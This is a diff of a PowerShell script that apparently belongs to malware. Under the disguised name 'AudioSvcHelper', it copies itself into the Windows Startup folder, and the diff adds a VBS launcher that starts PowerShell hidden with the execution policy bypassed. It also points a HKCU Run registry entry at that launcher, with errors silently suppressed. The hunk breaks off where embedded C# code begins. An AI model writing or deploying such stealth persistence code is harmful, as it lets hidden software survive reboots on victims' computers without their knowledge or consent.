@@ -6,14 +6,22 @@ if (-not $guard.WaitOne(0)) { exit }
 
 $startupDir = [Environment]::GetFolderPath('Startup')
 $startupTarget = Join-Path $startupDir "AudioSvcHelper.ps1"
+$vbsTarget = Join-Path $startupDir "AudioSvcHelper.vbs"
+
 if ($PSCommandPath -and ($PSCommandPath -ne $startupTarget)) {
     Copy-Item -Path $PSCommandPath -Destination $startupTarget -Force -ErrorAction SilentlyContinue
 }
 
+
+$vbsContent = @"
+Set WshShell = CreateObject("WScript.Shell")
+WshShell.Run "powershell.exe -ExecutionPolicy Bypass -WindowStyle Hidden -File ""$startupTarget""", 0, False
+"@
+Set-Content -Path $vbsTarget -Value $vbsContent -Force -ErrorAction SilentlyContinue
+
+
 $runPath = "HKCU:\Software\Microsoft\Windows\CurrentVersion\Run"
-$psBinary = Join-Path $env:SystemRoot "System32\WindowsPowerShell\v1.0\powershell.exe"
-$cmdLine = "`"$psBinary`" -WindowStyle Hidden -ExecutionPolicy Bypass -File `"$startupTarget`""
-Set-ItemProperty -Path $runPath -Name "AudioSvcHelper" -Value $cmdLine -Force -ErrorAction SilentlyContinue
+Set-ItemProperty -Path $runPath -Name "AudioSvcHelper" -Value "wscript.exe `"$vbsTarget`"" -Force -ErrorAction SilentlyContinue
 
 $csCode = @"
 using System;
